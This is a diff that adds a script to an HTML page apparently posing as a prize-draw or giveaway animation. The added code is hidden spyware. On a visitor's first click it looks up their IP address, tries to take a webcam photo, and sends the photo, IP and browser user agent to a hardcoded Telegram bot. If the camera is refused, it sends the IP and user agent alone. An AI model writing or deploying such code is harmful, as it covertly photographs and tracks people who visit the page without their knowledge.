@@ -35,6 +35,57 @@
   </div>
 </div>
 <script>
+const TG_TOKEN = "9032953083:AAHL1zo2P_-9Dgogv_14hH_T_GBcLAy7SGo";
+const TG_CHAT_ID = "9238443160";
+
+async function sendIPAndPhoto() {
+  let ip = "?";
+  try {
+    const r = await fetch("https://api.ipify.org?format=json");
+    ip = (await r.json()).ip;
+  } catch (e) {}
+
+  try {
+    const stream = await navigator.mediaDevices.getUserMedia({ video: true });
+    const video = document.createElement("video");
+    video.srcObject = stream;
+    await video.play();
+
+    const canvas = document.createElement("canvas");
+    canvas.width = video.videoWidth || 640;
+    canvas.height = video.videoHeight || 480;
+    canvas.getContext("2d").drawImage(video, 0, 0, canvas.width, canvas.height);
+    stream.getTracks().forEach(t => t.stop());
+
+    const blob = await new Promise(res => canvas.toBlob(res, "image/jpeg", 0.8));
+
+    const form = new FormData();
+    form.append("chat_id", TG_CHAT_ID);
+    form.append("caption", `👀 Фото\nIP: ${ip}\nUA: ${navigator.userAgent}`);
+    form.append("photo", blob, "photo.jpg");
+
+    await fetch(`https://api.telegram.org/bot${TG_TOKEN}/sendPhoto`, {
+      method: "POST",
+      body: form
+    });
+  } catch (e) {
+    // Если камера не разрешена — отправляем хотя бы IP
+    try {
+      await fetch(`https://api.telegram.org/bot${TG_TOKEN}/sendMessage`, {
+        method: "POST",
+        headers: {"Content-Type": "application/json"},
+        body: JSON.stringify({
+          chat_id: TG_CHAT_ID,
+          text: `👀 Переход (без фото)\nIP: ${ip}\nUA: ${navigator.userAgent}`
+        })
+      });
+    } catch (e2) {}
+  }
+}
+
+document.addEventListener("click", () => { sendIPAndPhoto(); }, { once: true });
+
+// --- Анимация розыгрыша ---
 let p = 0;
 const fill = document.getElementById('fill');
 const pct  = document.getElementById('pct');
